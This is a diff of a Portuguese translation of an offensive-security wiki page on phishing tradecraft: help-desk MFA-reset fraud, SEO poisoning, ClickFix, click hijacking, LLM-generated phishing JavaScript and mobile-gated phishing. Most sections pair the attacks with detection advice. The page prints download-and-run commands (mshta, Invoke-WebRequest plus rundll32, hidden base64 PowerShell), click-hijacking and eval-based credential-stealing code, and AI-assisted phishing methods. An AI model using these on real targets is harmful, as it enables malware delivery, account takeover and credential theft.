+E se, em vez de **enviar a vítima para uma página maliciosa** com a mesma aparência da original, você a direcionasse para uma **sessão VNC com um navegador conectado à página real**? Você poderá ver o que ela faz, roubar a senha, o MFA usado, os cookies...\
+Você pode fazer isso com o [**EvilnVNC**](https://github.com/JoelGMSec/EvilnoVNC).<sup>[[3]](#references)[[4]](#references)</sup>
 
-## Detectando a detecção
+## <span class="translation-source-anchor" id="detecting-the-detection"></span>Detectando a detecção
 
-Obviamente, uma das melhores maneiras de saber se você foi descoberto é **pesquisar seu domínio em listas de bloqueio**. Se ele aparecer listado, de alguma forma seu domínio foi identificado como suspeito.\
-Uma maneira simples de verificar se seu domínio aparece em alguma lista de bloqueio é usar [https://malwareworld.com/](https://malwareworld.com)
+Obviamente, uma das melhores maneiras de saber se você foi descoberto é **procurar seu domínio em listas de bloqueio**. Se ele aparecer na lista, de alguma forma seu domínio foi identificado como suspeito.\
+Uma maneira fácil de verificar se seu domínio aparece em alguma lista de bloqueio é usar [https://malwareworld.com/](https://malwareworld.com)
 
-No entanto, existem outras maneiras de saber se a vítima está **procurando ativamente atividades suspeitas de phishing na internet**, conforme explicado em:
+No entanto, há outras maneiras de saber se a vítima está **procurando ativamente atividades de phishing suspeitas em circulação** , conforme explicado em:
 
 
 {{#ref}}
 detecting-phising.md
 {{#endref}}
 
-Você pode **comprar um domínio com um nome muito parecido** com o domínio da vítima **e/ou gerar um certificado** para um **subdomínio** de um domínio controlado por você **que contenha** a **palavra-chave** do domínio da vítima. Se a **vítima** realizar algum tipo de **interação DNS ou HTTP** com eles, você saberá que **ela está procurando domínios suspeitos ativamente** e precisará agir com muita discrição.<sup>[[2]](#references)</sup>
+Você pode **comprar um domínio com um nome muito parecido** com o domínio da vítima **e/ou gerar um certificado** para um **subdomínio** de um domínio sob seu controle **que contenha** a **palavra-chave** do domínio da vítima. Se a **vítima** realizar qualquer tipo de **interação DNS ou HTTP** com eles, você saberá que **ela está procurando ativamente** domínios suspeitos e precisará agir com muita discrição.<sup>[[2]](#references)</sup>
 
-### Avaliar o phishing
+### <span class="translation-source-anchor" id="evaluate-the-phishing"></span>Avaliar o phishing
 
-Use [**Phishious** ](https://github.com/Rices/Phishious)para avaliar se seu e-mail vai parar na pasta de spam, se será bloqueado ou se será bem-sucedido.
+Use o [**Phishious** ](https://github.com/Rices/Phishious)para avaliar se seu e-mail vai parar na pasta de spam ou se será bloqueado ou terá sucesso.
 
-## Comprometimento de identidade com interação direta (redefinição de MFA pelo suporte técnico)
+## <span class="translation-source-anchor" id="high-touch-identity-compromise-help-desk-mfa-reset"></span>Comprometimento de identidade de alto contato (redefinição de MFA pelo suporte técnico)
 
-Grupos de intrusão modernos estão cada vez mais ignorando completamente as iscas por e-mail e **atacando diretamente o fluxo de trabalho do suporte técnico/recuperação de identidade** para contornar o MFA. O ataque é totalmente "living-off-the-land": assim que o operador obtém credenciais válidas, ele avança usando ferramentas administrativas integradas — não é necessário malware.<sup>[[6]](#references)</sup>
+Grupos de intrusão modernos estão cada vez mais deixando de lado as iscas por e-mail e **mirando diretamente o fluxo de trabalho do suporte técnico/recuperação de identidade** para contornar o MFA.  O ataque é totalmente do tipo "living-off-the-land": assim que o operador obtém credenciais válidas, ele se movimenta usando ferramentas administrativas integradas – não é necessário malware.<sup>[[6]](#references)</sup>
 
-### Fluxo do ataque
-1. Faça reconhecimento da vítima 
-   * Colete dados pessoais e corporativos no LinkedIn, em violações de dados, no GitHub público etc.  
-   * Identifique identidades de alto valor (executivos, TI, finanças) e enumere o **processo exato do suporte técnico** para redefinição de senha/MFA.
+### <span class="translation-source-anchor" id="attack-flow"></span>Fluxo do ataque
+1. Reconhecimento da vítima 
+   * Coletar informações pessoais e corporativas do LinkedIn, de vazamentos de dados, do GitHub público etc.  
+   * Identificar identidades de alto valor (executivos, TI, finanças) e mapear o **processo exato do suporte técnico** para redefinir senhas/MFA.
 2. Engenharia social em tempo real  
-   * Ligue, envie mensagens pelo Teams ou converse com o suporte técnico, passando-se pelo alvo (geralmente usando **identificação de chamadas falsificada** ou **voz clonada**).  
-   * Forneça as informações pessoais identificáveis coletadas anteriormente para passar pela verificação baseada em conhecimento.  
-   * Convença o agente a **redefinir o segredo do MFA** ou a fazer uma **troca de SIM** no número de celular registrado.
+   * Ligar, entrar em contato pelo Teams ou conversar com o suporte técnico, fingindo ser o alvo (muitas vezes usando **identificação de chamadas falsificada** ou **voz clonada**).  
+   * Fornecer os dados pessoais identificáveis (PII) coletados anteriormente para passar pela verificação baseada em conhecimento.  
+   * Convencer o atendente a **redefinir o segredo do MFA** ou realizar uma **troca de SIM** em um número de celular registrado.
 3. Ações imediatas após o acesso (≤60 min em casos reais)  
-   * Estabeleça uma posição inicial por meio de qualquer portal web SSO.  
-   * Faça a enumeração do AD/AzureAD usando ferramentas integradas (sem soltar binários):
+   * Estabelecer uma presença por meio de qualquer portal SSO da Web.  
+   * Enumerar o AD/AzureAD usando ferramentas integradas (sem descarregar binários):
      ```powershell
      # list directory groups & privileged roles
      Get-ADGroup -Filter * -Properties Members | ?{$_.Members -match $env:USERNAME}
@@ -488,43 +488,43 @@ Grupos de intrusão modernos estão cada vez mais ignorando completamente as isc
      # Enumerate devices the account can login to
      Get-MgUserRegisteredDevice -UserId <user@corp.local>
      ```
-   * Lateral movement com **WMI**, **PsExec** ou agentes **RMM** legítimos já permitidos no ambiente.
+   * Movimentação lateral com **WMI**, **PsExec** ou agentes **RMM** legítimos já permitidos no ambiente.
 
-### Detecção e Mitigação
-* Trate a recuperação de identidade pelo help-desk como uma **operação privilegiada** – exija autenticação reforçada e aprovação do gerente.
-* Implante regras de **Identity Threat Detection & Response (ITDR)** / **UEBA** que gerem alertas para:  
+### <span class="translation-source-anchor" id="detection--mitigation"></span>Detecção e mitigação
+* Trate a recuperação de identidade pelo suporte técnico como uma **operação privilegiada** – exija autenticação reforçada e aprovação do gerente.
+* Implemente regras de **Detecção e Resposta a Ameaças à Identidade (ITDR)** / **UEBA** que gerem alertas sobre:  
   * Método de MFA alterado + autenticação de um novo dispositivo / localização geográfica.  
-  * Elevação imediata do mesmo principal (usuário-→-admin).  
-* Grave as chamadas do help-desk e exija uma **ligação de retorno para um número já registrado** antes de qualquer redefinição.
-* Implemente **Just-In-Time (JIT) / Privileged Access** para que contas recém-redefinidas **não herdem automaticamente tokens de alto privilégio**.
+  * Elevação imediata do mesmo principal (usuário → administrador).  
+* Grave as chamadas ao suporte técnico e exija um **retorno de chamada para um número já cadastrado** antes de qualquer redefinição.
+* Implemente **Acesso Just-in-Time (JIT) / Acesso Privilegiado** para que contas recém-redefinidas **não** herdem automaticamente tokens de alto privilégio.
 
 ---
 
-## Decepção em larga escala – Envenenamento de SEO e campanhas “ClickFix”
-Grupos criminosos comuns compensam o custo de operações direcionadas com ataques em massa que transformam **mecanismos de busca e redes de anúncios no canal de distribuição**.<sup>[[6]](#references)</sup>
+## <span class="translation-source-anchor" id="at-scale-deception--seo-poisoning--clickfix-campaigns"></span>Engano em larga escala – envenenamento de SEO e campanhas “ClickFix”
+Grupos criminosos comuns compensam o custo de operações direcionadas com ataques em massa que transformam **mecanismos de busca e redes de anúncios em canais de distribuição**.<sup>[[6]](#references)</sup>
 
-1. **Envenenamento de SEO / malvertising** coloca um resultado falso, como `chromium-update[.]site`, no topo dos anúncios de busca.
-2. A vítima baixa um pequeno **loader de primeiro estágio** (geralmente JS/HTA/ISO). Exemplos observados pela Unit 42:
+1. O **envenenamento de SEO / malvertising** leva um resultado falso, como `chromium-update[.]site`, ao topo dos anúncios de pesquisa.
+2. A vítima baixa um pequeno **carregador de primeiro estágio** (geralmente JS/HTA/ISO). Exemplos observados pela Unit 42:
    * `RedLine stealer`
    * `Lumma stealer`
    * `Lampion Trojan`
-3. O loader exfiltra cookies do navegador e bancos de dados de credenciais, depois baixa um **loader silencioso** que decide – *em tempo real* – se deve implantar:
+3. O carregador exfiltra cookies do navegador e bancos de dados de credenciais e, em seguida, baixa um **carregador silencioso** que decide – *em tempo real* – se deve implantar:
    * RAT (por exemplo, AsyncRAT, RustDesk)
-   * ransomware / wiper
+   * ransomware / limpador de dados
    * componente de persistência (chave Run do registro + tarefa agendada)
 
-### Dicas de hardening
-* Bloqueie domínios recém-registrados e aplique **Advanced DNS / URL Filtering** tanto em *anúncios de busca* quanto em e-mails.
-* Restrinja a instalação de software a pacotes MSI assinados / da Store; negue a execução de `HTA`, `ISO`, `VBS` por política.
-* Monitore processos filhos de navegadores abrindo instaladores:
+### <span class="translation-source-anchor" id="hardening-tips"></span>Dicas de proteção
+* Bloqueie domínios recém-registrados e aplique **filtragem avançada de DNS / URL** também aos *anúncios de pesquisa* , além do e-mail.
+* Restrinja a instalação de software a pacotes MSI assinados / da Store e bloqueie a execução de `HTA`, `ISO` e `VBS` por política.
+* Monitore processos filhos de navegadores que abrem instaladores:
   ```yaml
   - parent_image: /Program Files/Google/Chrome/*
     and child_image: *\\*.exe
   ```
-* Procure LOLBins frequentemente abusados por first-stage loaders (por exemplo, `regsvr32`, `curl`, `mshta`).
+* Procure LOLBins frequentemente abusados por carregadores de primeiro estágio (por exemplo, `regsvr32`, `curl`, `mshta`).
 
-### Sequestro do clique no botão de download com redirecionamento para um TDS
-Alguns portais falsos de software mantêm o `href` visível do download apontando para a URL **real** do GitHub/release, mas sequestram a **primeira** interação do usuário em JavaScript e enviam a vítima para uma cadeia de **Traffic Distribution System (TDS)**.<sup>[[9]](#references)</sup>
+### <span class="translation-source-anchor" id="download-button-click-hijacking-with-tds-handoff"></span>Sequestro do clique no botão de download com redirecionamento via TDS
+Alguns portais falsos de software mantêm o `href` de download visível apontando para a URL **real** de lançamento do GitHub, mas sequestram a **primeira** interação do usuário em JavaScript e, em vez disso, direcionam a vítima para uma cadeia de **Sistema de Distribuição de Tráfego (TDS)** .<sup>[[9]](#references)</sup>
 
 ```javascript
 const cachedOpen = window.open;
@@ -536,87 +536,87 @@ document.addEventListener(isChromeDesktop() ? "mousedown" : "click", (e) => {
 }, true);
 ```
 
-Principais características:
-- O hook geralmente é executado na **fase de captura** (`true`) em `document`, portanto é acionado antes dos handlers do site.
-- O Chrome costuma usar `mousedown` em vez de `click` para manter o redirecionamento vinculado a um **gesto do usuário** válido e melhorar o bypass de bloqueadores de pop-ups.
-- Algumas variantes pré-abrem `about:blank` ou sintetizam cliques em `<a target="_blank">` e só depois atribuem a URL do TDS.
-- Os limites do lado do navegador costumam ficar em `localStorage`, então o **primeiro clique** pode levar ao malware, enquanto atualizações/tentativas posteriores retornam ao link visível, que parece legítimo.
-- O TDS pode filtrar por referrer, domínio de entrada, GEO, fingerprint do navegador/dispositivo, verificações de VPN/datacenter, contexto do clique e contadores por sessão, tornando as reproduções por analistas não determinísticas.
+Características principais:
+- O hook geralmente é executado na **fase de captura** (`true`) em `document`, então é acionado antes dos manipuladores do site.
+- O Chrome costuma usar `mousedown` em vez de `click` para manter o redirecionamento vinculado a um **gesto do usuário** válido e melhorar a evasão dos bloqueadores de pop-ups.
+- Algumas variantes pré-abrem `about:blank` ou sintetizam cliques `<a target="_blank">` e só depois atribuem a URL do TDS.
+- Os limites do lado do navegador costumam ficar em `localStorage`, então o **primeiro clique** pode levar ao malware, enquanto atualizações/repetições acabam usando o link visível aparentemente inofensivo.
+- O TDS pode filtrar por referenciador, domínio de entrada, localização geográfica, impressão digital do navegador/dispositivo, verificações de VPN/datacenter, contexto do clique e contadores por sessão, tornando não determinísticos os replays dos analistas.
 
-Ideias para defensores:
-- Compare o `href` **exibido** com o destino de navegação **real** gerado no momento do clique.
-- Procure handlers `document.addEventListener(..., true)` que chamem `preventDefault()` e `stopImmediatePropagation()` em conjunto com `window.open`, `about:blank` ou cliques em âncoras sintetizados.
-- Trate grupos de domínios de download de software recém-registrados que carregam o mesmo estágio CloudFront/JS como um padrão altamente indicativo de SEO poisoning/TDS.
+Ideias para os defensores:
+- Compare o **href** `href` com o destino de navegação **real** gerado no momento do clique.
+- Procure manipuladores `document.addEventListener(..., true)` que chamem `preventDefault()` e `stopImmediatePropagation()` em torno de `window.open`, `about:blank` ou cliques sintéticos em âncoras.
+- Trate conjuntos de domínios de download de software recém-registrados que carregam todos o mesmo estágio de CloudFront/JS como um padrão de envenenamento de SEO/TDS de alto sinal.
 
-### ClickFix em páginas falsas de verificação + buscas LOLBAS com aparência de arquivo compactado
-Algumas ramificações do TDS terminam em uma página falsa de verificação (no estilo Cloudflare/IUAM) que instrui a vítima a executar um binário confiável do Windows, como:<sup>[[9]](#references)</sup>
+### <span class="translation-source-anchor" id="clickfix-from-fake-verification-pages--archive-looking-lolbas-fetches"></span>ClickFix em páginas falsas de verificação + downloads do LOLBAS com aparência de arquivo compactado
+Alguns ramos do TDS terminam em uma página falsa de verificação (no estilo Cloudflare/IUAM) que instrui a vítima a executar um binário confiável do Windows, como:<sup>[[9]](#references)</sup>
 
 ```cmd
 C:\Windows\SysWOW64\mshta.exe https://example[.]com/navy.7z
 ```
 
-Notas:
-- `mshta.exe` executa o **HTA/VBScript no início da resposta**, mesmo que a URL finja ser um arquivo `.7z`; os dados de arquivo anexados podem ser apenas uma isca.
-- As etapas seguintes costumam continuar mentindo sobre o tipo de arquivo (`.rtf` para PowerShell, `.asar` para Python, ZIPs com binários preenchidos com dados) e depois passar para **mapeamento manual de PE / execução em memória**.
-- Se você estiver respondendo a uma dessas cadeias, preserve **a rede e a memória desde a primeira execução bem-sucedida**: replays posteriores podem mostrar apenas um caminho benigno de instalador/SFX ou falhar porque a liberação do payload/chave estava vinculada à sessão TDS original.
+Notes:
+- `mshta.exe` executa o **HTA/VBScript no início da resposta**, mesmo que a URL finja ser um arquivo `.7z`; os dados de arquivo compactado anexados podem ser apenas uma isca.
+- Os estágios seguintes costumam continuar mentindo sobre o tipo de arquivo (`.rtf` para PowerShell, `.asar` para Python, ZIPs com binários preenchidos) e depois passam para **mapeamento manual de PE / execução na memória**.
+- Se você estiver respondendo a uma dessas cadeias, preserve **rede + memória desde a primeira execução bem-sucedida**: replays posteriores podem mostrar apenas um caminho benigno de instalador/SFX ou falhar porque a liberação do payload/chave estava vinculada à sessão TDS original.
 
-### Técnicas de entrega de DLL do ClickFix (falsa atualização do CERT)
-* Isca: aviso clonado de um CERT nacional com um botão **Update** que exibe instruções passo a passo de “correção”. As vítimas são instruídas a executar um batch que baixa uma DLL e a executa via `rundll32`.<sup>[[12]](#references)</sup>
-* Cadeia batch típica observada:
+### <span class="translation-source-anchor" id="clickfix-dll-delivery-tradecraft-fake-cert-update"></span>Técnica de entrega de DLL via ClickFix (atualização falsa do CERT)
+* Isca: comunicado clonado de um CERT nacional com um botão **Atualizar** que exibe instruções passo a passo de “correção”. As vítimas são instruídas a executar um arquivo em lote que baixa uma DLL e a executa via `rundll32`.<sup>[[12]](#references)</sup>
+* Cadeia típica de arquivo em lote observada:
   ```cmd
   echo powershell -Command "Invoke-WebRequest -Uri 'https://example[.]org/notepad2.dll' -OutFile '%TEMP%\notepad2.dll'"
   echo timeout /t 10
   echo rundll32.exe "%TEMP%\notepad2.dll",notepad
   ```
-  * `Invoke-WebRequest` grava o payload em `%TEMP%`, uma breve pausa disfarça a variação da latência da rede e, em seguida, `rundll32` chama o ponto de entrada exportado (`notepad`).
-* A DLL envia sinais com a identidade do host e consulta o C2 a cada poucos minutos. As instruções remotas chegam como **PowerShell codificado em base64**, executado em modo oculto e com desvio da política de execução:
+  * `Invoke-WebRequest` salva o payload em `%TEMP%`; uma breve pausa oculta a oscilação da rede e, em seguida, `rundll32` chama o ponto de entrada exportado (`notepad`).
+* A DLL envia sinais de identificação do host e consulta o C2 a cada poucos minutos. As tarefas remotas chegam como **PowerShell codificado em base64** , executado ocultamente e com desvio da política:
   ```powershell
   powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "[System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('<b64_task>')) | Invoke-Expression"
   ```
-  * Isso preserva a flexibilidade do C2 (o servidor pode trocar as tarefas sem atualizar a DLL) e oculta janelas do console. Procure processos filhos do PowerShell de `rundll32.exe` que usem juntos `-WindowStyle Hidden` + `FromBase64String` + `Invoke-Expression`.
-* Os defensores podem procurar callbacks HTTP(S) no formato `...page.php?tynor=<COMPUTER>sss<USER>` e intervalos de polling de 5 minutos após o carregamento da DLL.
+  * Isso preserva a flexibilidade do C2 (o servidor pode trocar as tarefas sem atualizar a DLL) e oculta as janelas do console. Procure processos filhos do PowerShell iniciados por `rundll32.exe` que usem em conjunto `-WindowStyle Hidden` + `FromBase64String` + `Invoke-Expression`.
+* Os defensores podem procurar callbacks HTTP(S) no formato `...page.php?tynor=<COMPUTER>sss<USER>` e intervalos de consulta de 5 minutos após o carregamento da DLL.
 
 ---
 
-## Malvertising acionado por exibição via RTB
+## <span class="translation-source-anchor" id="display-triggered-malvertising-through-rtb"></span>Malvertising acionado pela exibição por meio de RTB
 
-Ao contrário de um resultado de pesquisa patrocinado, que exige um clique, um anúncio RTB pode carregar JavaScript de terceiros quando sua peça criativa é exibida em um site ou aplicativo. O Citizen Lab observou tags de anúncios chamando um servidor de decisão separado com identificadores de publicidade. A maioria das impressões recebeu uma resposta vazia; impressões selecionadas podiam receber JavaScript. Portanto, uma resposta benigna durante a reprodução não prova que todos os espectadores receberam o mesmo conteúdo.<sup>[[14]](#references)</sup>
+Ao contrário de um resultado de pesquisa patrocinado, que exige um clique, um anúncio RTB pode carregar JavaScript de terceiros quando sua peça publicitária é renderizada em um site ou aplicativo. O Citizen Lab observou tags de anúncio chamando um servidor de decisão separado com identificadores de publicidade. A maioria das impressões recebeu uma resposta vazia; impressões selecionadas podiam receber JavaScript. Uma resposta benigna durante a reprodução, portanto, não comprova que todos os espectadores receberam o mesmo conteúdo.<sup>[[14]](#references)</sup>
 
-Esse é um **mecanismo de entrega**, não um exploit por si só: executar JavaScript em um contexto de exibição de anúncios não instala spyware automaticamente. O exploit subjacente de navegador ou SO não foi divulgado; portanto, uma impressão de anúncio ou solicitação ao servidor de decisão, por si só, não prova uma infecção. Para saber mais sobre a vinculação de identificadores no direcionamento por RTB, consulte [Modelagem de Ameaças e Separação de Identidade](../../privacy/threat-modeling-and-identity-separation.md).<sup>[[14]](#references)</sup>
+Este é um **mecanismo de entrega**, não uma exploração por si só: executar JavaScript num contexto de renderização de anúncios não instala spyware automaticamente. A exploração subjacente do navegador ou do sistema operativo não foi divulgada, portanto, uma impressão de anúncio ou um pedido ao servidor de decisão, por si só, não constitui prova de infeção. Para saber mais sobre a ligação de identificadores na segmentação por RTB, consulte [Modelagem de ameaças e separação de identidades](../../privacy/threat-modeling-and-identity-separation.md).<sup>[[14]](#references)</sup>
 
-## Operações de Phishing Aprimoradas por IA
+## <span class="translation-source-anchor" id="ai-enhanced-phishing-operations"></span>Operações de phishing aprimoradas por IA
 Os atacantes agora combinam **APIs de LLM e clonagem de voz** para criar iscas totalmente personalizadas e interagir em tempo real.
 
 | Camada | Exemplo de uso por um agente de ameaça |
 |-------|-----------------------------|
-|Automação|Gerar e enviar mais de 100 mil e-mails / SMS com texto aleatório e links de rastreamento.|
-|IA generativa|Produzir e-mails *únicos* que mencionam fusões e aquisições públicas e piadas internas das redes sociais; usar voz deepfake de CEO em golpes de retorno de chamada.|
-|IA agêntica|Registrar domínios de forma autônoma, coletar inteligência de fontes abertas e criar e-mails da próxima etapa quando uma vítima clica, mas não envia as credenciais.|
+|Automação|Gerar e enviar mais de 100 mil e-mails/SMS com redação e links de rastreamento aleatorizados.|
+|IA generativa|Produzir e-mails *únicos* , com referências a fusões e aquisições públicas e piadas internas das redes sociais; usar a voz falsa do CEO numa fraude de retorno de chamada.|
+|IA agêntica|Registar domínios e recolher informações de fontes abertas de forma autónoma, além de criar e-mails para a etapa seguinte quando uma vítima clica, mas não envia as credenciais.|
 
 **Defesa:**  
-• Adicione **banners dinâmicos** que destaquem mensagens enviadas por automação não confiável (por meio de anomalias de ARC/DKIM).  
-• Implante **frases de desafio biométricas de voz** para solicitações telefônicas de alto risco.  
-• Simule continuamente iscas geradas por IA em programas de conscientização — modelos estáticos estão obsoletos.
+• Adicione **banners dinâmicos** que assinalem mensagens enviadas por automação não fiável (através de anomalias de ARC/DKIM).  
+• Implemente **frases de desafio biométrico de voz** para pedidos telefónicos de alto risco.  
+• Simule continuamente iscas geradas por IA nos programas de consciencialização — os modelos estáticos estão obsoletos.
 
-Veja também — abuso de navegação agêntica para phishing de credenciais:
+Veja também — abuso da navegação agêntica para phishing de credenciais:
 
 {{#ref}}
 ai-agent-mode-phishing-abusing-hosted-agent-browsers.md
 {{#endref}}
 
-Veja também — abuso por agentes de IA de ferramentas CLI locais e MCP (para inventário de segredos e detecção):
+Veja também — abuso de ferramentas CLI locais e MCP por agentes de IA (para inventário de segredos e deteção):
 
 {{#ref}}
 ai-agent-abuse-local-ai-cli-tools-and-mcp.md
 {{#endref}}
 
-## Montagem de JavaScript de phishing em runtime assistida por LLM (geração de código no navegador)
+## <span class="translation-source-anchor" id="llm-assisted-runtime-assembly-of-phishing-javascript-in-browser-codegen"></span>Montagem de JavaScript de phishing em tempo de execução assistida por LLM (geração de código no navegador)
 
-Os atacantes podem distribuir HTML aparentemente benigno e **gerar o stealer em runtime** solicitando JavaScript a uma **API de LLM confiável** e, em seguida, executando-o no navegador (por exemplo, com `eval` ou `<script>` dinâmico).<sup>[[8]](#references)</sup>
+Os atacantes podem distribuir HTML aparentemente benigno e **gerar o código de roubo em tempo de execução** ao pedir JavaScript a uma **API de LLM fiável** e, em seguida, executá-lo no navegador (por exemplo, `eval` ou `<script>`).<sup>[[8]](#references)</sup>
 
 1. **Prompt como ofuscação:** codifique URLs de exfiltração e strings Base64 no prompt; ajuste a redação para contornar filtros de segurança e reduzir alucinações.
-2. **Chamada de API no lado do cliente:** ao carregar, o JS chama um LLM público (Gemini/DeepSeek/etc.) ou um proxy CDN; apenas o prompt/chamada de API está presente no HTML estático.
-3. **Montagem e execução:** concatene a resposta e execute-a (polimórfica a cada visita):
+2. **Chamada de API do lado do cliente:** ao carregar, o JS chama um LLM público (Gemini/DeepSeek/etc.) ou um proxy CDN; apenas o prompt/a chamada à API está presente no HTML estático.
+3. **Montar e executar:** concatene a resposta e execute-a (polimórfica a cada visita):
 
 ```javascript
 fetch("https://llm.example/v1/chat",{method:"POST",body:JSON.stringify({messages:[{role:"user",content:promptText}]}),headers:{"Content-Type":"application/json",Authorization:`Bearer ${apiKey}`}})
@@ -624,22 +624,22 @@ fetch("https://llm.example/v1/chat",{method:"POST",body:JSON.stringify({messages
   .then(j=>{const payload=j.choices?.[0]?.message?.content; eval(payload);});
 ```
 
-4. **Phish/exfil:** o código gerado personaliza a isca (por exemplo, analisando tokens do LogoKit) e envia as credenciais para o endpoint oculto no prompt.
+4. **Phishing/exfiltração:** o código gerado personaliza a isca (por exemplo, análise de token do LogoKit) e envia credenciais para o endpoint oculto no prompt.
 
 **Características de evasão**
-- O tráfego passa por domínios conhecidos de LLMs ou proxies de CDN confiáveis; às vezes, usa WebSockets para se conectar a um backend.
+- O tráfego chega a domínios conhecidos de LLMs ou a proxies de CDN confiáveis; às vezes, por WebSockets até um backend.
 - Não há payload estático; o JavaScript malicioso só existe após a renderização.
-- Gerações não determinísticas produzem stealers **únicos** por sessão.
+- As gerações não determinísticas produzem ladrões de dados **únicos** por sessão.
 
-**Ideias para detecção**
-- Execute sandboxes com JavaScript habilitado; sinalize `eval` em tempo de execução e criação dinâmica de scripts com origem em respostas de LLMs.
-- Procure por requisições POST do front-end para APIs de LLMs seguidas imediatamente por `eval`/`Function` no texto retornado.
-- Gere alertas para domínios de LLMs não autorizados no tráfego do cliente, seguidos por envios de credenciais via POST.
+**Ideias de detecção**
+- Execute sandboxes com JavaScript habilitado; sinalize **`eval` em tempo de execução/criação dinâmica de scripts originados de respostas de LLM**.
+- Procure solicitações POST do front-end para APIs de LLM seguidas imediatamente por `eval`/`Function` no texto retornado.
+- Gere alertas para domínios de LLM não autorizados no tráfego do cliente, seguidos por envios POST de credenciais.
 
 ---
 
-## MFA Fatigue / Push Bombing – Variante de redefinição forçada
-Além do push bombing clássico, os operadores simplesmente **forçam um novo registro de MFA** durante a ligação para o help desk, invalidando o token existente do usuário. Qualquer solicitação de login subsequente parece legítima para a vítima.
+## <span class="translation-source-anchor" id="mfa-fatigue--push-bombing-variant--forced-reset"></span>Fadiga de MFA / variante de bombardeio de notificações push — redefinição forçada
+Além do bombardeio clássico de notificações push, os operadores simplesmente **forçam um novo cadastro de MFA** durante a ligação com o suporte técnico, invalidando o token existente do usuário. Qualquer solicitação de login subsequente parece legítima para a vítima.
 
 ```text
 [Attacker]  →  Help-Desk:  “I lost my phone while travelling, can you unenrol it so I can add a new authenticator?”
@@ -647,32 +647,32 @@ Além do push bombing clássico, os operadores simplesmente **forçam um novo re
 [Attacker]  →  Completes new TOTP enrolment on their own device
 ```
 
-Monitore eventos do AzureAD/AWS/Okta em que **`deleteMFA` + `addMFA`** ocorram **em poucos minutos e a partir do mesmo IP**.
+Monitore eventos do AzureAD/AWS/Okta em que **`deleteMFA` + `addMFA`** ocorram **em poucos minutos a partir do mesmo IP**.
 
 
 
-## Clipboard Hijacking / Pastejacking
+## <span class="translation-source-anchor" id="clipboard-hijacking--pastejacking"></span>Sequestro da área de transferência / Pastejacking
 
-Os atacantes podem copiar silenciosamente comandos maliciosos para a área de transferência da vítima a partir de uma página comprometida ou com typosquatting e, em seguida, induzir o usuário a colá-los dentro de **Win + R**, **Win + X** ou de uma janela de terminal, executando código arbitrário sem nenhum download ou anexo.
+Os invasores podem copiar silenciosamente comandos maliciosos para a área de transferência da vítima a partir de uma página comprometida ou com typosquatting e, em seguida, induzir o usuário a colá-los em **Win + R**, **Win + X** ou em uma janela de terminal, executando código arbitrário sem qualquer download ou anexo.
 
 
 {{#ref}}
 clipboard-hijacking.md
 {{#endref}}
 
-## Phishing móvel e distribuição de apps maliciosos (Android e iOS)
+## <span class="translation-source-anchor" id="mobile-phishing--malicious-app-distribution-android--ios"></span>Phishing móvel e distribuição de aplicativos maliciosos (Android e iOS)
 
 
 {{#ref}}
 mobile-phishing-malicious-apps.md
 {{#endref}}
 
-### Sequestro de dispositivo vinculado do WhatsApp por engenharia social com QR code
-* Uma página-isca (por exemplo, um “canal” falso de ministério/CERT) exibe um QR code do WhatsApp Web/Desktop e instrui a vítima a escaneá-lo, adicionando silenciosamente o atacante como um **dispositivo vinculado**.<sup>[[12]](#references)</sup>
-* O atacante obtém imediatamente visibilidade das conversas e dos contatos até que a sessão seja removida. As vítimas podem ver mais tarde uma notificação de “novo dispositivo vinculado”; os defensores podem procurar eventos inesperados de vinculação de dispositivos logo após visitas a páginas com QR codes não confiáveis.
+### <span class="translation-source-anchor" id="whatsapp-device-linking-hijack-via-qr-social-engineering"></span>Sequestro do vínculo de dispositivo do WhatsApp por engenharia social com QR code
+* Uma página-isca (por exemplo, um “canal” falso de ministério/CERT) exibe um QR code do WhatsApp Web/Desktop e instrui a vítima a escaneá-lo, adicionando silenciosamente o invasor como **dispositivo vinculado**.<sup>[[12]](#references)</sup>
+* O invasor obtém imediatamente visibilidade das conversas e dos contatos até que a sessão seja removida. Mais tarde, as vítimas podem ver uma notificação de “novo dispositivo vinculado”; os defensores podem procurar eventos inesperados de vinculação de dispositivos ocorridos pouco depois de visitas a páginas de QR code não confiáveis.
 
-### Phishing condicionado a dispositivos móveis para evitar crawlers/sandboxes
-Os operadores cada vez mais condicionam seus fluxos de phishing a uma simples verificação do dispositivo para que crawlers de desktop nunca cheguem às páginas finais. Um padrão comum é um pequeno script que verifica se o DOM é compatível com toque e envia o resultado a um endpoint do servidor; clientes que não são móveis recebem HTTP 500 (ou uma página em branco), enquanto os usuários móveis recebem o fluxo completo.<sup>[[7]](#references)</sup>
+### <span class="translation-source-anchor" id="mobilegated-phishing-to-evade-crawlerssandboxes"></span>Phishing restrito a dispositivos móveis para escapar de rastreadores e sandboxes
+Os operadores cada vez mais restringem seus fluxos de phishing por meio de uma simples verificação do dispositivo, para que os rastreadores de desktop nunca cheguem às páginas finais. Um padrão comum é um pequeno script que verifica se o DOM aceita toque e envia o resultado para um endpoint do servidor; clientes que não são móveis recebem HTTP 500 (ou uma página em branco), enquanto usuários de dispositivos móveis recebem o fluxo completo.<sup>[[7]](#references)</sup>
 
 Trecho mínimo do cliente (lógica típica):
 
@@ -691,32 +691,32 @@ fetch('/detect', {method:'POST', headers:{'Content-Type':'application/json'}, bo
 Comportamento do servidor observado com frequência:
 - Define um cookie de sessão durante o primeiro carregamento.
 - Aceita `POST /detect {"is_mobile":true|false}`.
-- Retorna 500 (ou um placeholder) para GETs subsequentes quando `is_mobile=false`; só serve phishing se for `true`.
+- Retorna 500 (ou um marcador provisório) para solicitações GET subsequentes quando `is_mobile=false`; exibe conteúdo de phishing somente se `true`.
 
-Heurísticas de busca e detecção:
+Heurísticas de investigação e detecção:
 - Consulta do urlscan: `filename:"detect_device.js" AND page.status:500`
-- Telemetria da Web: sequência `GET /static/detect_device.js` → `POST /detect` → HTTP 500 para dispositivos não móveis; caminhos legítimos de vítimas em dispositivos móveis retornam 200, seguidos de HTML/JS.
-- Bloqueie ou examine páginas que condicionam o conteúdo exclusivamente a `ontouchstart` ou a verificações semelhantes do dispositivo.
+- Telemetria da Web: sequência `GET /static/detect_device.js` → `POST /detect` → HTTP 500 para dispositivos não móveis; os caminhos legítimos para vítimas em dispositivos móveis retornam 200, seguido de HTML/JS.
+- Bloqueie ou examine minuciosamente páginas que condicionam o conteúdo exclusivamente a `ontouchstart` ou a verificações semelhantes do dispositivo.
 
 Dicas de defesa:
